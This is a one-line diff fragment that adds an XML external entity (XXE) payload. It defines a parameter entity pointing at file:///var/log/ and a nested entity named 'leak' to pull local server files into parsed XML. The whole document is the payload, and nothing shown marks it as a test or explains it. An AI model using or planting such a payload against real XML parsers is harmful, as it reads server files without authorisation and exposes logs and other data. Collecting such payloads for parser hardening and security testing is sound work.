@@ -1,0 +1,1 @@
+<!ENTITY % f SYSTEM "file:///var/log/"><!ENTITY % e "<!ENTITY leak '%f;'>">%e;
